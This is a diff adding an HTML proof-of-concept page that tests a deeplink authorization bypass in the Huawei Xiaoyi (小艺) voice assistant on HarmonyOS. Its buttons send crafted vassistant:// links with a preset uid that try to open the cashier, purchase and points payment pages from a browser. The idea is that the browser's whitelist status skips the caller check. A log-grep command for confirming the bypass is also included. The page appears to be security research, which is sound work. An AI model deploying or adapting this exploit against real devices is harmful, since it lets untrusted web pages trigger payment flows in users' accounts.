@@ -1,0 +1,107 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>小艺 vassistant:// deeplink 支付页验证</title>
+<style>
+  body { font-family: -apple-system, "HarmonyOS Sans", "Segoe UI", sans-serif; background:#f5f6fa; margin:0; padding:16px; }
+  .card { background:#fff; border-radius:12px; padding:16px; margin-bottom:14px; box-shadow:0 1px 4px rgba(0,0,0,.08); }
+  h1 { font-size:18px; margin:0 0 4px; }
+  .sub { font-size:12px; color:#888; margin-bottom:12px; }
+  .btn { display:block; width:100%; padding:14px 0; margin:8px 0; border:none; border-radius:10px;
+         font-size:15px; font-weight:600; color:#fff; cursor:pointer; }
+  .btn:active { opacity:.85; }
+  .b1 { background:#f56c2d; } .b2 { background:#e60000; } .b3 { background:#8a2be2; }
+  .b4 { background:#0066cc; } .b5 { background:#00a854; } .b6 { background:#666; }
+  .log { background:#111; color:#0f0; font-size:12px; padding:10px; border-radius:8px; min-height:80px; white-space:pre-wrap; word-break:break-all; }
+  .uid-box { display:flex; gap:8px; margin:10px 0; }
+  .uid-box input { flex:1; padding:10px; border:1px solid #ccc; border-radius:8px; font-size:14px; }
+  .uid-box button { padding:10px 14px; border:none; border-radius:8px; background:#333; color:#fff; cursor:pointer; }
+  .warn { background:#fff7e6; border:1px solid #ffd591; color:#ad6800; padding:10px; border-radius:8px; font-size:12px; margin-top:10px; }
+</style>
+</head>
+<body>
+
+<div class="card">
+  <h1>小艺 vassistant:// deeplink 支付页验证（浏览器拉起）</h1>
+  <div class="sub">验证假设：浏览器（com.huawei.hmos.browser）在 UNINSTALLED_BUNDLE_NAME_WHITE_LIST 白名单内 → isFromWhiteList=true → 绕过 shareOrPush 清 flags 门禁 → 拉起收银台</div>
+
+  <div class="uid-box">
+    <input id="uid" type="text" value="10086000911002479" placeholder="uid">
+    <button onclick="saveUid()">应用 uid</button>
+  </div>
+
+  <button class="btn b1" onclick="openUrl('cashier')">① 收银台 cashierpage（from=shareH5）</button>
+  <button class="btn b2" onclick="openUrl('cashier-push')">② 收银台 cashierpage（from=pushH5）</button>
+  <button class="btn b3" onclick="openUrl('aipurchase')">③ 购买页 aipurchasepage（from=shareH5）</button>
+  <button class="btn b4" onclick="openUrl('aipoints')">④ 积分页 aipointspage（from=shareH5）</button>
+  <button class="btn b5" onclick="openUrl('cashier-agent')">⑤ 收银台 + agentId=1（对照）</button>
+  <button class="btn b6" onclick="openUrl('main')">⑥ 仅主对话（from=shareH5，对照）</button>
+
+  <div class="warn">
+    说明：① 需在 <b>HarmonyOS 真机浏览器</b> 打开本页；② 点按钮后若拉起小艺收银台/支付页 = 假设成立（浏览器白名单绕过）；
+    若只跳主对话 = 假设不成立或 scheme 未放行。③ 同时用 <code>hdc hilog | grep -E "isRequestInWhiteList|setBillingFlagsAndSuperlink|untrusted caller|openBillingSheetFromFlags|uid not same"</code> 抓日志。
+  </div>
+</div>
+
+<div class="card">
+  <div class="sub">执行日志</div>
+  <div id="log" class="log">[就绪] 点击上方按钮触发 vassistant:// deeplink...</div>
+</div>
+
+<script>
+  const UID_KEY = 'poc_billing_uid';
+  const uidInput = document.getElementById('uid');
+  const logEl = document.getElementById('log');
+
+  function saveUid() { localStorage.setItem(UID_KEY, uidInput.value.trim()); log('uid 已保存: ' + uidInput.value.trim()); }
+  function getUid() { return uidInput.value.trim() || localStorage.getItem(UID_KEY) || '10086000911002479'; }
+
+  function log(msg) {
+    const ts = new Date().toLocaleTimeString();
+    logEl.textContent = `[${ts}] ${msg}\n` + logEl.textContent;
+    if (logEl.textContent.length > 4000) logEl.textContent = logEl.textContent.slice(0, 4000);
+  }
+
+  function openUrl(scene) {
+    const uid = getUid();
+    const base = 'vassistant://voice/main?';
+    let uri = '';
+    switch (scene) {
+      case 'cashier':
+        uri = `${base}from=shareH5&startmode=cashierpage&uid=${uid}`;
+        break;
+      case 'cashier-push':
+        uri = `${base}from=pushH5&startmode=cashierpage&uid=${uid}`;
+        break;
+      case 'aipurchase':
+        uri = `${base}from=shareH5&startmode=aipurchasepage&uid=${uid}`;
+        break;
+      case 'aipoints':
+        uri = `${base}from=shareH5&startmode=aipointspage&uid=${uid}`;
+        break;
+      case 'cashier-agent':
+        uri = `${base}from=shareH5&startmode=cashierpage&uid=${uid}&agentId=1`;
+        break;
+      case 'main':
+        uri = `${base}from=shareH5&text=hello`;
+        break;
+    }
+    log('触发: ' + uri);
+    // 浏览器拉起自定义 scheme：location.href 触发系统路由
+    try {
+      window.location.href = uri;
+      log('已发起跳转，等待系统拉起小艺...');
+    } catch (e) {
+      log('跳转异常: ' + e.message);
+    }
+  }
+
+  // 初始 uid 从本地存储恢复
+  const saved = localStorage.getItem(UID_KEY);
+  if (saved) uidInput.value = saved;
+</script>
+
+</body>
+</html>
